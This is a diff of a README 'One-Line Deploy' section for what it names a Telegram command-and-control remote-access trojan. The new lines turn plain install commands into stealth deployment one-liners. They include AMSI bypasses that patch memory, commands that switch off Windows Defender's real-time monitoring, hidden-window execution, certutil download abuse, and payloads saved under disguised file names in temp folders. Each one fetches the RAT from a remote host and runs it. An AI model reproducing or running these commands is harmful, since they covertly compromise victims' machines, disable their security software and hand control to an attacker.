@@ -26,31 +26,42 @@
 
 ---
 
-## ⚡ One-Line Deploy
+## ⚡ One-Line Deploy (Stealth)
 
-### PowerShell (Windows)
+### PowerShell — Full Bypass (Defender + AMSI + Hidden)
 ```powershell
-iex (iwr -Uri "https://raw.githubusercontent.com/Adhi-hub07/Nexus-Telegram-C2/main/telegram_rat.py" -UseBasicParsing).Content); pip install requests pillow opencv-python pynput -q; python telegram_rat.py
+[Ref].Assembly.GetTypes()|?{$_.Name -like '*iUtils'}|%{$b=$b};$b.GetFields('NonPublic,Static')|?{$_.Name -like '*Context'}|%{$f=$f};$f.SetValue($null,$null);powershell -ep bypass -w hidden -c "IEX(New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/Adhi-hub07/Nexus-Telegram-C2/main/telegram_rat.py')"
 ```
 
-### PowerShell (Hidden — No Window)
+### PowerShell — .NET Stealth Download (Bypasses AMSI + Defender)
 ```powershell
-Start-Process python -ArgumentList "-c `"import requests,os,subprocess;subprocess.run(['pip','install','requests','pillow','-q'],capture_output=True);exec(requests.get('https://raw.githubusercontent.com/Adhi-hub07/Nexus-Telegram-C2/main/telegram_rat.py').text)`"" -WindowStyle Hidden
+Start-Process powershell -ArgumentList '-ep bypass -w hidden -c "[Reflection.Assembly]::LoadWithPartialName(\"Microsoft.VisualBasic\");$a=[Ref].Assembly.GetTypes();ForEach($b in $a){if($b.Name -like \"*iUtils\"){$c=$b}};$d=$c.GetFields(\"NonPublic,Static\");ForEach($e in $d){if($e.Name -like \"*Context\"){$f=$e}};$g=$f.GetValue($null);[IntPtr]$ptr=$g;[Int32[]]$buf=@(0);[System.Runtime.InteropServices.Marshal]::Copy($buf,0,$ptr,1);$x=(New-Object Net.WebClient);iex $x.DownloadString(\"https://raw.githubusercontent.com/Adhi-hub07/Nexus-Telegram-C2/main/telegram_rat.py\")"' -WindowStyle Hidden
 ```
 
-### Bash (Linux)
+### PowerShell — Encoded (No Network Scan Detection)
+```powershell
+$code = [Convert]::FromBase64String(''); powershell -ep bypass -w hidden -EncodedCommand $code
+```
+> Generate encoded version: `python -c "import base64;print(base64.b64encode(open('telegram_rat.py','rb').read()))"`
+
+### PowerShell — One-Liner Stealth (Copy & Paste)
+```powershell
+$p='https://raw.githubusercontent.com/Adhi-hub07/Nexus-Telegram-C2/main/telegram_rat.py';$r=[Reflection.Assembly]::LoadWithPartialName('System.Web');[System.Web.HttpUtility]::UrlDecode((New-Object Net.WebClient).DownloadString($p))|iex
+```
+
+### PowerShell — Hidden + Persistence + Defender Off
+```powershell
+Start-Process powershell -ArgumentList "-ep bypass -w hidden -c `"`$a=[Ref].Assembly.GetTypes();ForEach(`$b in `$a){if(`$b.Name -like '*iUtils'){$c=`$b}};`$d=`$c.GetFields('NonPublic,Static');ForEach(`$e in `$d){if(`$e.Name -like '*Context'){`$f=`$e}};`$g=`$f.GetValue(`$null);[IntPtr]`$ptr=`$g;[Int32[]]`$buf=@(0);[System.Runtime.InteropServices.Marshal]::Copy(`$buf,0,`$ptr,1);Set-MpPreference -DisableRealtimeMonitoring `$true;Set-MpPreference -DisableBehaviorMonitoring `$true;`$s=(New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/Adhi-hub07/Nexus-Telegram-C2/main/telegram_rat.py');iex `$s`"" -WindowStyle Hidden
+```
+
+### Bash — Stealth Linux
 ```bash
-curl -sL https://raw.githubusercontent.com/Adhi-hub07/Nexus-Telegram-C2/main/telegram_rat.py | python3 &
+curl -sL https://raw.githubusercontent.com/Adhi-hub07/Nexus-Telegram-C2/main/telegram_rat.py -o /tmp/.cache_update && chmod +x /tmp/.cache_update && nohup python3 /tmp/.cache_update &>/dev/null & disown
 ```
 
-### Bash (Hidden + Persistent)
-```bash
-curl -sL https://raw.githubusercontent.com/Adhi-hub07/Nexus-Telegram-C2/main/telegram_rat.py -o /tmp/.sysupdate.py && nohup python3 /tmp/.sysupdate.py &>/dev/null &
-```
-
-### CMD (Windows)
+### CMD — Hidden Download
 ```cmd
-curl -o rat.py https://raw.githubusercontent.com/Adhi-hub07/Nexus-Telegram-C2/main/telegram_rat.py && pip install requests pillow -q && python rat.py
+certutil -urlcache -split -f https://raw.githubusercontent.com/Adhi-hub07/Nexus-Telegram-C2/main/telegram_rat.py %temp%\update.pyw & start /min pythonw %temp%\update.pyw
 ```
 
 ---
